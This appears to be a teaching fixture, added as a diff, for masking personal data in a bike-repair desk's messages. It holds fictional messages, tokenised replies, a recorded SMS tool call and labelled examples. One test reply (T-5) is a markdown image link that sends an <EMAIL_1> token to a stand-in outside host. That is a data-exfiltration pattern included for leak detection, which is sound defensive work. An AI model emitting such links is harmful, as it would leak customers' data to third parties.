@@ -1,0 +1,122 @@
+{
+  "note": "Made-up inbound messages for lesson 15.1. 'personal' lists every value a reviewer marked as personal data; 'needed' lists values that look like personal data to a careless pattern but that the desk needs in the clear.",
+  "draft_case": {
+    "conversation": "conv-501",
+    "customer": "C-1041",
+    "text": "Hi, this is Priya Nair. Please move my full service to Friday and text me on +44 7700 900123 when it is done. My partner Tomasz Zielinski (t.zielinski@example.net) will collect the bike. If he cannot come, text me again on +44 7700 900123.",
+    "scripted_reply": "Hello <PERSON_1>, your full service is moved to Friday. We will text <PHONE_1> when the bike is ready, and <PERSON_2> can collect it.",
+    "recorded_tool_call": {
+      "name": "send_sms",
+      "input": {
+        "to": "<PHONE_1>",
+        "body": "Hi <PERSON_1>, your bike is ready. <PERSON_2> can collect it today."
+      }
+    }
+  },
+  "second_conversation": {
+    "conversation": "conv-502",
+    "text": "Aoife Byrne here. Can you email the invoice to aoife.byrne@example.com?"
+  },
+  "odd_replies": [
+    {
+      "id": "T-1",
+      "what": "tokens copied exactly",
+      "text": "Hello <PERSON_1>, we will text <PHONE_1> on Friday."
+    },
+    {
+      "id": "T-2",
+      "what": "a token the vault never issued",
+      "text": "Hello <PERSON_1>, I have also told <PERSON_3> about the change."
+    },
+    {
+      "id": "T-3",
+      "what": "a token with its brackets lost",
+      "text": "Hello PERSON_1, we will text <PHONE_1> on Friday."
+    },
+    {
+      "id": "T-4",
+      "what": "a raw address the vault never saw",
+      "text": "Hello <PERSON_1>, I copied in workshop.manager@example.org as well."
+    },
+    {
+      "id": "T-5",
+      "what": "a good token inside a link",
+      "text": "All done. ![status](https://img.collect-stats.example/p.png?d=<EMAIL_1>)"
+    }
+  ],
+  "labelled": [
+    {
+      "id": "M-01",
+      "text": "This is Priya Nair, my number is +44 7700 900123.",
+      "personal": [
+        "Priya Nair",
+        "+44 7700 900123"
+      ],
+      "needed": []
+    },
+    {
+      "id": "M-02",
+      "text": "Send the quote to t.zielinski@example.net please. Tomasz",
+      "personal": [
+        "t.zielinski@example.net",
+        "Tomasz"
+      ],
+      "needed": []
+    },
+    {
+      "id": "M-03",
+      "text": "Aoife Byrne here. The frame number is 4401 2291 0033 and the booking is B-2291.",
+      "personal": [
+        "Aoife Byrne"
+      ],
+      "needed": [
+        "4401 2291 0033",
+        "B-2291"
+      ]
+    },
+    {
+      "id": "M-04",
+      "text": "Can you deliver to 14 Canal Street, flat 3? Ring 07700 900321 when you are outside.",
+      "personal": [
+        "14 Canal Street, flat 3",
+        "07700 900321"
+      ],
+      "needed": []
+    },
+    {
+      "id": "M-05",
+      "text": "My brother Deepak will bring the bike in. His email is deepak.n@example.org.",
+      "personal": [
+        "Deepak",
+        "deepak.n@example.org"
+      ],
+      "needed": []
+    },
+    {
+      "id": "M-06",
+      "text": "What does a full service cost, and are you open on 24 12 2026?",
+      "personal": [],
+      "needed": [
+        "24 12 2026"
+      ]
+    },
+    {
+      "id": "M-07",
+      "text": "Please tell Aoife Byrne that the part number 7700 9004 5611 has arrived.",
+      "personal": [
+        "Aoife Byrne"
+      ],
+      "needed": [
+        "7700 9004 5611"
+      ]
+    },
+    {
+      "id": "M-08",
+      "text": "My address changed to 9 Mill Lane. The phone number is the same as before.",
+      "personal": [
+        "9 Mill Lane"
+      ],
+      "needed": []
+    }
+  ]
+}
